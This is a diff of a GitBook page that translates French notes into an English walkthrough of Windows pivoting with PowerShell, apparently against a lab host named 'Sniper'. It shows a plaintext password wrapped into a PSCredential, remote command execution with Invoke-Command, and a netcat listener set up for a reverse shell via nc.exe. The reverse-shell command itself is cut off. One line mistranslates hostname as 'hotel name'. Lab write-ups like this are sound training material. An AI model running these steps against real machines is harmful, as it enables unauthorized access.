@@ -1,24 +1,45 @@
 ---
+description: >-
+  Offensive security notes for Windows Pivoting (PowerShell), with practical
+  commands, exploitation workflow, validation steps, and pentesting context.
 icon: check-to-slot
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Pivotement Windows (PowerShell)
+# Windows Pivoting (PowerShell)
 
 ### PowerShell
 
-Nous avons lancé PowerShell sur notre machine d'attaque :
+We launched PowerShell on our attack machine:
 
 ```bash
 powershell
 ```
 
-Nous avons récupéré le nom de l'environnement Windows avec la commande `hostname`, et avons constaté que le nom d'hôte était `Sniper`.
+We have now recovered the Windows environment name with the `hostname` command, and have confirmed that the hotel name is `Sniper`.
 
 ```powershell
 hostname
 ```
 
-Ensuite, nous avons créé une variable pour l'utilisateur `Chris` et une autre pour le mot de passe en utilisant `ConvertTo-SecureString` :
+Next, we created a variable for the user `Chris` and another for the password using `ConvertTo-SecureString`:
 
 ```powershell
 $user = "Sniper\Chris"
@@ -28,31 +49,31 @@ $user = "Sniper\Chris"
 $password = ConvertTo-SecureString '36mEAhz/B8xQ~2VM' -AsPlainText -Force
 ```
 
-Puis, nous avons créé un objet `PSCredential` pour pouvoir exécuter des commandes à distance sur la machine cible :
+So, we have created a `PSCredential` object to be able to execute commands at a distance on the machine:
 
 ```bash
 $cred = New-Object System.Management.Automation.PSCredential($user, $password)
 ```
 
-**Exécution de commandes à distance :**\
-Nous avons utilisé la commande suivante pour exécuter `whoami` à distance et valider l'accès :
+**Executing remote commands:**\
+We have now used the following command to execute `whoami` remotely and validate the accesses:
 
 ```powershell
 Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {whoami}
 ```
 
-* Cela nous a permis de confirmer que nous étions bien connectés en tant que **Chris**.
+* This allowed us to confirm that we were indeed connected as **Chris**.
 
 <figure><img src="../../.gitbook/assets/{C164E196-15F9-47E9-8181-332E588D62FD}.png" alt=""><figcaption></figcaption></figure>
 
 **Reverse shell :**\
-Pour obtenir un accès complet au système, nous avons mis en place un listener sur le port 4444 :
+To gain full access to the system, we set up a listener on port 4444:
 
 ```bash
 rlwrap nc -nlvp 4444
 ```
 
-Ensuite, nous avons exécuté un reverse shell en utilisant `nc.exe` depuis notre serveur SMB :
+Next, we ran a reverse shell using `nc.exe` from our SMB server:
 
 {% code overflow="wrap" %}
 ```powershell
